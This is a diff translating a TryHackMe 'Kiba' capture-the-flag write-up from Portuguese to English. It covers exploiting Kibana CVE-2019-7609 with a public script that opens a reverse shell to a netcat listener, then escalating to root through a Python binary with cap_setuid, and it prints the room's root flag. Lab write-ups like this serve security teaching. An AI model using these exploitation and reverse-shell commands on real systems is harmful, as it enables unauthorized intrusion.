@@ -1,38 +1,38 @@
 # TryHackMe - Kiba Write-up
 
-Write-up detalhado da máquina **Kiba** do TryHackMe.
+Detailed write-up of the **Kiba** machine from TryHackMe.
 
 ---
 
-# Reconhecimento
+# Reconnaissance
 
-Inicialmente realizei um scan básico utilizando scripts padrão do Nmap para identificar serviços e versões em execução no alvo:
+Initially, I performed a basic scan using standard Nmap scripts to identify services and versions running on the target:
 
 ```bash
 nmap 10.XX.XXX.XX -sS -sC -sV
 ```
 
-### Resultado
+### Result
 
 ```bash
 22/tcp open  ssh   OpenSSH 7.2p2 Ubuntu
 80/tcp open  http  Apache httpd 2.4.18
 ```
 
-## Análise inicial
+## Initial Analysis
 
-- **Porta 22:** serviço SSH disponível.
-- **Porta 80:** servidor web Apache em execução.
+- **Port 22:** SSH service available.
+- **Port 80:** Apache web server running.
 
-À primeira vista o alvo parecia possuir uma superfície de ataque relativamente pequena, contendo apenas SSH e uma aplicação web exposta.
+At first glance, the target appeared to have a relatively small attack surface, exposing only SSH and a web application.
 
-Entretanto, scans rápidos podem deixar passar serviços executando em portas menos comuns. Por esse motivo foi realizada uma enumeração mais abrangente:
+However, quick scans may miss services running on uncommon ports. For this reason, a more comprehensive enumeration was performed:
 
 ```bash
 nmap -p- 10.XX.XXX.XX -T4
 ```
 
-### Resultado
+### Result
 
 ```bash
 22/tcp   open  ssh       OpenSSH 7.2p2 Ubuntu
@@ -41,25 +41,25 @@ nmap -p- 10.XX.XXX.XX -T4
 5601/tcp open  http      Elasticsearch Kibana
 ```
 
-## Análise
+## Analysis
 
-A descoberta da porta **5601** alterou completamente o foco da investigação.
+The discovery of port **5601** completely changed the focus of the investigation.
 
-Inicialmente a análise estava concentrada no servidor Apache presente na porta 80. Entretanto, aplicações como o Kibana frequentemente possuem vulnerabilidades conhecidas associadas a versões específicas.
+Initially, the analysis was concentrated on the Apache server running on port 80. However, applications such as Kibana often contain known vulnerabilities associated with specific versions.
 
 ---
 
-# Enumeração do Kibana
+# Kibana Enumeration
 
-Através da interface web do Kibana, acessando a seção **Management**, foi possível identificar a versão em execução.
+Through the Kibana web interface, by accessing the **Management** section, it was possible to identify the running version.
 
 <img width="690" height="566" alt="Kibana Version" src="https://github.com/user-attachments/assets/d72e79c8-1476-4452-82c6-557404bfe66a"/>
 
-Após identificar a versão da aplicação, iniciei pesquisas em busca de vulnerabilidades conhecidas relacionadas a ela.
+After identifying the application version, I began researching known vulnerabilities related to it.
 
-Foi identificada a vulnerabilidade **CVE-2019-7609**, uma falha de **Remote Code Execution (RCE)** que permite execução remota de comandos em versões vulneráveis do Kibana.
+The vulnerability **CVE-2019-7609** was identified, a **Remote Code Execution (RCE)** flaw that allows remote command execution on vulnerable versions of Kibana.
 
-Para exploração foi utilizado o seguinte projeto:
+The following project was used for exploitation:
 
 ```bash
 git clone https://github.com/LandGrey/CVE-2019-7609.git
@@ -69,23 +69,23 @@ cd CVE-2019-7609
 
 ---
 
-# Configuração do Listener
+# Listener Setup
 
-Antes de executar o exploit foi necessário configurar um listener na máquina atacante para receber a reverse shell:
+Before executing the exploit, it was necessary to configure a listener on the attacking machine to receive the reverse shell:
 
 ```bash
 nc -lnvp 9999
 ```
 
-Onde:
+Where:
 
-- **9999** → porta utilizada para receber a conexão reversa
+- **9999** → port used to receive the reverse connection
 
 ---
 
-# Exploração
+# Exploitation
 
-Com o listener ativo, foi executado o exploit:
+With the listener active, the exploit was executed:
 
 ```bash
 python2 CVE-2019-7609-kibana-rce.py \
@@ -95,16 +95,16 @@ python2 CVE-2019-7609-kibana-rce.py \
 --shell
 ```
 
-## Parâmetros utilizados
+## Parameters Used
 
-| Parâmetro | Descrição |
+| Parameter | Description |
 |------------|------------|
-| `-u` | URL do alvo |
-| `-host` | IP da interface VPN (tun0) |
-| `-port` | Porta utilizada pelo listener |
-| `--shell` | Solicita uma reverse shell |
+| `-u` | Target URL |
+| `-host` | VPN interface IP (tun0) |
+| `-port` | Port used by the listener |
+| `--shell` | Requests a reverse shell |
 
-### Resultado
+### Result
 
 ```bash
 [+] http://10.XX.XXX.XX:5601 maybe exists CVE-2019-7609 vulnerability
@@ -112,34 +112,34 @@ python2 CVE-2019-7609-kibana-rce.py \
 [+] reverse shell completely!
 ```
 
-Retornando ao listener:
+Returning to the listener:
 
 ```bash
 connect to [10.XXX.XXX.XX]
 from [10.XX.XXX.XX]
 ```
 
-Foi obtido acesso inicial ao sistema.
+Initial access to the system was successfully obtained.
 
 <img width="611" height="119" alt="Reverse Shell" src="https://github.com/user-attachments/assets/c1f2cf73-d771-490d-b5ed-01901b4e9b73"/>
 
 ---
 
-# Enumeração Pós-Exploração
+# Post-Exploitation Enumeration
 
-Após obter acesso inicial foi realizada uma busca pela primeira flag:
+After obtaining initial access, a search was performed for the first flag:
 
 ```bash
 find / -name user.txt 2>/dev/null
 ```
 
-### Resultado
+### Result
 
 ```bash
 /home/kiba/user.txt
 ```
 
-Leitura da flag:
+Reading the flag:
 
 ```bash
 cat /home/kiba/user.txt
@@ -149,85 +149,85 @@ cat /home/kiba/user.txt
 
 ---
 
-# Escalação de Privilégios
+# Privilege Escalation
 
-Inicialmente foi verificado se o usuário atual possuía permissões sudo:
+Initially, it was verified whether the current user had sudo privileges:
 
 ```bash
 sudo -l
 ```
 
-### Resultado
+### Result
 
 ```bash
 Sorry, user kiba may not run sudo
 ```
 
-Nenhuma permissão sudo foi encontrada.
+No sudo permissions were found.
 
-Como alternativa, foi realizada uma enumeração das Linux Capabilities presentes no sistema:
+As an alternative, an enumeration of Linux Capabilities present on the system was performed:
 
 ```bash
 getcap -r / 2>/dev/null
 ```
 
-### Resultado
+### Result
 
 ```bash
 /home/kiba/.hackmeplease/python3 = cap_setuid+ep
 ```
 
-## Análise
+## Analysis
 
-A capability:
+The capability:
 
 ```bash
 cap_setuid+ep
 ```
 
-permite alterar o UID do processo executado.
+allows changing the UID of the executed process.
 
-Como o binário possuía a capability necessária para modificar o UID, foi possível utilizá-lo para alterar o UID atual para **0**, correspondente ao usuário **root**.
+Since the binary possessed the required capability to modify the UID, it was possible to use it to change the current UID to **0**, corresponding to the **root** user.
 
-Exploração:
+Exploitation:
 
 ```bash
 ./python3 -c 'import os; os.setuid(0); os.system("/bin/bash")'
 ```
 
-### Resultado
+### Result
 
 ```bash
 root@kiba:/home/kiba#
 ```
 
-Privilégios elevados obtidos com sucesso.
+Privileges were successfully escalated.
 
 <img width="699" height="90" alt="Root Shell" src="https://github.com/user-attachments/assets/f7c09d61-1195-414c-b0bc-f29e1cd68d6a"/>
 
 ---
 
-# Captura da Flag Root
+# Capturing the Root Flag
 
-Busca pela flag:
+Searching for the flag:
 
 ```bash
 find / -name root.txt 2>/dev/null
 ```
 
-### Resultado
+### Result
 
 ```bash
 /root/root.txt
 ```
 
-Leitura:
+Reading the file:
 
 ```bash
 cat /root/root.txt
 ```
 
-Resultado:
+Result:
 
 ```bash
 THM{pr1v1lege_escalat1on_us1ng_capab1l1t1es}
@@ -235,17 +235,17 @@ THM{pr1v1lege_escalat1on_us1ng_capab1l1t1es}
 
 ---
 
-# Conclusão
+# Conclusion
 
-O comprometimento ocorreu devido à exposição de uma instância vulnerável do Kibana contendo a **CVE-2019-7609**, permitindo execução remota de comandos e obtenção do acesso inicial ao sistema.
+The compromise occurred due to the exposure of a vulnerable Kibana instance containing **CVE-2019-7609**, allowing remote command execution and initial system access.
 
-Posteriormente, através da enumeração local, foi identificada uma configuração inadequada de **Linux Capabilities**, permitindo elevação de privilégios até **root**.
+Later, through local enumeration, a misconfiguration involving **Linux Capabilities** was identified, allowing privilege escalation to **root**.
 
-Esse fluxo demonstra a importância de:
+This attack flow highlights the importance of:
 
-- Manter aplicações atualizadas
-- Restringir exposição de serviços internos
-- Monitorar capabilities em sistemas Linux
-- Aplicar hardening adequado em ambientes de produção
+- Keeping applications updated
+- Restricting exposure of internal services
+- Monitoring Linux capabilities
+- Applying proper hardening in production environments
 
 ---
